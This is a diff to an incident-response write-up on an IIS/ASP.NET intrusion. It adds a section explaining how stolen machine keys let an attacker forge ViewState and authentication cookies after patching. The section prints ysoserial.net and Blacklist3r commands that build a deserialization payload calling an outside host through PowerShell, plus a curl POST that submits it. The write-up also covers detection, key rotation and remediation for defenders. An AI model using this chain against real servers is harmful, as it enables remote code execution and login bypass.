@@ -72,6 +72,8 @@ curl -g -s "http://203.0.113.10/(X(A))/:[REDACTED: KEY_READ_PAYLOAD]/.../default
 
 No child process. No disk write inside `wwwroot`. No dropped file. Just memory reads and an HTTP response—which is exactly why this phase evaded process-creation telemetry and file-integrity monitoring.
 
+The stolen keys were the real backdoor here, not a byproduct. An interactive shell can be killed by EDR and erased by a reboot; a machine key is trust material the application keeps using. As long as the keys stay the same, the attacker can mint valid-looking requests with no exploit and no shell—even after NemesIIS itself is patched. The reverse-shell attempt in Phase 3 was opportunistic; this was the persistence. We unpack exactly how that works in [Section 6](#6-the-backdoor-behind-the-backdoor-forging-viewstate-after-the-patch).
+
 ### Phase 3 — The shell attempt (`T1059.003` / `T1059.001`)
 
 On one host the attacker escalated to an interactive shell by spawning `cmd.exe`, which in turn launched an encoded PowerShell reverse shell. On the host, the process ancestry told the whole story:
@@ -203,7 +205,84 @@ flowchart TD
 
 > **Defender takeaway:** If an adversary extracts `ValidationKey` and `DecryptionKey`, simply patching the underlying web vulnerability is **not enough**. Those keys can still be used to forge `ViewState` payloads or session cookies until the keys themselves are regenerated. Notice, too, that the only signal for the quiet path is at the web tier—IIS/WAF request telemetry—not on the endpoint.
 
-## 6. How Endpoint Telemetry Stopped Shell & Loader Attempts
+## 6. The Backdoor Behind the Backdoor: Forging ViewState After the Patch
+
+The key theft in Phase 2 was not a side quest—it was the actual objective. An interactive shell is loud and disposable; a machine key is quiet and durable. It is trust material the application keeps using, so it survives a reboot, a password reset, and—crucially—the patch that closes NemesIIS itself.
+
+Here is the mental model: the bug was the front door. The keys are a set of master keys to the locks *inside* the house. Patching the front door does not change the interior locks. As long as `ValidationKey` and `DecryptionKey` stay the same, an attacker can mint requests the application will accept, with no exploit and no shell.
+
+### Why the keys matter after patching
+
+ASP.NET uses the `machineKey` for two jobs:
+
+- **Integrity (MAC):** `ValidationKey` signs `ViewState` and other payloads so tampering is rejected.
+- **Confidentiality:** `DecryptionKey` encrypts `ViewState` and forms-authentication tickets.
+
+If you hold both keys (and know the algorithms), you can produce **valid** signed and encrypted data that the server cannot distinguish from its own. That gives two independent capabilities:
+
+1. **Re-authenticate** — forge a forms-authentication ticket for any username and skip the login entirely.
+2. **Re-exploit** — forge `ViewState` carrying a serialized gadget that ASP.NET deserializes on the server, leading back to RCE.
+
+Both work after the root-cause patch, because they depend on the key, not on the bug.
+
+### From stolen keys to RCE: the ViewState / ysoserial path
+
+This is the well-documented chain that tools such as **Blacklist3r** and **ysoserial.net** automate (see the [Claranet / NotSoSecure write-up](#references--further-reading) for a full walkthrough). The short version:
+
+1. **Find a page with ViewState.** Any `.aspx` page that emits `__VIEWSTATE` (and usually `__VIEWSTATEGENERATOR`) will do.
+2. **Recover or derive the parameters.** The validation and decryption algorithms, the keys, the generator, and often the target path and app path.
+3. **Build a gadget.** `ysoserial.net` wraps a .NET deserialization gadget (`TextFormattingRunProperties` or `TypeConfuseDelegate`) into a correctly signed and encrypted `__VIEWSTATE`.
+4. **POST it back.** The server validates the MAC, decrypts, deserializes—and runs the payload.
+
+If the keys were only *pre-shared* and never exposed through RCE, Blacklist3r's `AspDotNetWrapper.exe` tests a key list against a captured `__VIEWSTATE` blob:
+
+```text
+AspDotNetWrapper.exe --keypath MachineKeys.txt ^
+  --encrypteddata [REDACTED: VIEWSTATE_BLOB] ^
+  --purpose=viewstate --valalgo=sha1 --decalgo=aes ^
+  --modifier [REDACTED: VIEWSTATEGENERATOR] --macdecode --legacy
+```
+
+In this incident the attacker did not need to guess: `ValidationKey` and `DecryptionKey` were already in hand from Phase 2. With them, `ysoserial.net` generates the payload directly.
+
+**MAC-only `ViewState` (validation key, no encryption):**
+
+```text
+ysoserial.exe -p ViewState -g TextFormattingRunProperties ^
+  -c "powershell.exe Invoke-WebRequest -Uri http://203.0.113.50/[REDACTED: MARKER]" ^
+  --generator=[REDACTED: VIEWSTATEGENERATOR] ^
+  --validationalg="SHA1" ^
+  --validationkey="[REDACTED: VALIDATION_KEY]"
+```
+
+**Encrypted `ViewState` (validation + decryption keys):**
+
+```text
+ysoserial.exe -p ViewState -g TextFormattingRunProperties ^
+  -c "powershell.exe Invoke-WebRequest -Uri http://203.0.113.50/[REDACTED: MARKER]" ^
+  --path="/content/default.aspx" --apppath="/" ^
+  --decryptionalg="AES" --decryptionkey="[REDACTED: DECRYPTION_KEY]" ^
+  --validationalg="SHA1" --validationkey="[REDACTED: VALIDATION_KEY]"
+```
+
+The output is a base64 `__VIEWSTATE` that is then submitted like an ordinary postback:
+
+```bash
+curl -s -o /dev/null -w "%{http_code}\n" \
+  -X POST "http://203.0.113.10/content/default.aspx" \
+  --data-urlencode "__VIEWSTATE=<ysoserial output>" \
+  --data-urlencode "__VIEWSTATEGENERATOR=[REDACTED: VIEWSTATEGENERATOR]"
+```
+
+A successful deserialization often answers `500` with *"The state information is invalid for this page and might be corrupted"*—while the gadget has already executed. The Claranet write-up confirms success with an out-of-band callback; in this incident that callback would have reached the attacker's file server. The forged authentication cookie is the quieter half of the same primitive: the attacker presents it to bypass login and land back on an administrative page, no credentials required.
+
+> The attacker's plan was never "patch-proof exploit." It was "patch-proof key." The shell was the noisy attempt; the stolen keys were the quiet fallback that would still work on Day 30 if nobody rotated them.
+
+### Why machine-key rotation is the real cleanup
+
+Every forged cookie and every forged `__VIEWSTATE` is a signature made with the old key. Rotate `machineKey`—new `ValidationKey` and `DecryptionKey`, deployed consistently across the farm—and the server recomputes the MAC with the new key, so the old payloads fail validation instantly. Patching closes the front door; rotation changes the interior locks. You need both. This is exactly what burned the attacker's haul on the six affected hosts.
+
+## 7. How Endpoint Telemetry Stopped Shell & Loader Attempts
 
 Once activity shifted from in-memory reads to OS command execution, host visibility caught it immediately. When `w3wp.exe` attempted to spawn `cmd.exe` and encoded `powershell.exe` commands, **Sysmon** recorded the exact process ancestry chain:
 
@@ -257,7 +336,7 @@ W3CIISLog
 | order by RequestCount desc
 ```
 
-## 7. Controls That Worked vs. Gaps Identified
+## 8. Controls That Worked vs. Gaps Identified
 
 | Layer | Outcome | Defensive Lesson |
 | :--- | :--- | :--- |
@@ -268,7 +347,7 @@ W3CIISLog
 | **Egress Filtering** | **Blocked staging & callbacks** | Restricting outbound connections from web-tier hosts stopped external staging lookups on non-standard ports. |
 | **In-Memory Inspection Gap** | **Initially missed** | In-process reads spawned no child processes, underscoring why web-tier WAF/IIS log telemetry matters. |
 
-## 8. Remediation Checklist for IIS / ASP.NET Teams
+## 9. Remediation Checklist for IIS / ASP.NET Teams
 
 When responding to or hardening against unauthenticated ASP.NET framework flaws, apply all four steps—not just the patch:
 
@@ -291,3 +370,35 @@ Get-WebConfigurationProperty -PSPath "MACHINE/WEBROOT/APPHOST" `
 Process-ancestry EDR rules saved the hosts from interactive compromise, and fast patching closed the front door—but **machine-key regeneration** was what truly finished the remediation. Without rotating keys after an in-process IIS incident, an attacker who only touched memory once can still hold the keys to your session integrity long after the patch lands.
 
 The attack chain is short—scan, exploit, harvest keys, try to hold a shell—and every link has a corresponding ATT&CK technique and a place to detect it. The quiet link is the one to build coverage for first.
+
+---
+
+## References & Further Reading
+
+**ViewState deserialization & machine keys**
+
+- Claranet / NotSoSecure — *Exploiting ViewState Deserialization using Blacklist3r and YSoSerial.Net*: <https://www.claranet.com/us/blog/2019-06-13-exploiting-viewstate-deserialization-using-blacklist3r-and-ysoserialnet>
+- Soroush Dalili — *Exploiting Deserialisation in ASP.NET via ViewState*: <https://soroush.secproject.com/blog/2019/04/exploiting-deserialisation-in-asp-net-via-viewstate/>
+- ysoserial.net — .NET deserialization payload generator: <https://github.com/pwntester/ysoserial.net/>
+- Blacklist3r — pre-shared machine-key detection: <https://github.com/NotSoSecure/Blacklist3r>
+- viewgen — alternative ViewState generator: <https://github.com/0xacb/viewgen>
+- PortSwigger — *ASP.NET ViewState without MAC enabled*: <https://portswigger.net/kb/issues/00400600_asp-net-viewstate-without-mac-enabled>
+
+**Microsoft guidance & configuration**
+
+- *Farewell, EnableViewStateMac*: <https://devblogs.microsoft.com/aspnet/farewell-enableviewstatemac/>
+- *Secure ASP.NET ViewState*: <https://devblogs.microsoft.com/aspnet/secure-asp-net-viewstate/>
+
+**MITRE ATT&CK**
+
+- Exploit Public-Facing Application (T1190): <https://attack.mitre.org/techniques/T1190/>
+- Active Scanning: Vulnerability Scanning (T1595.002): <https://attack.mitre.org/techniques/T1595/002/>
+- Unsecured Credentials: Credentials In Files (T1552.001): <https://attack.mitre.org/techniques/T1552/001/>
+- Forge Web Credentials (T1606): <https://attack.mitre.org/techniques/T1606/>
+- Use Alternate Authentication Material: Web Session Cookie (T1550.004): <https://attack.mitre.org/techniques/T1550/004/>
+- Command and Scripting Interpreter (T1059): <https://attack.mitre.org/techniques/T1059/>
+- Server Software Component: Web Shell (T1505.003): <https://attack.mitre.org/techniques/T1505/003/>
+- Ingress Tool Transfer (T1105): <https://attack.mitre.org/techniques/T1105/>
+- Application Layer Protocol: Web Protocols (T1071.001): <https://attack.mitre.org/techniques/T1071/001/>
+- Exfiltration Over C2 Channel (T1041): <https://attack.mitre.org/techniques/T1041/>
+
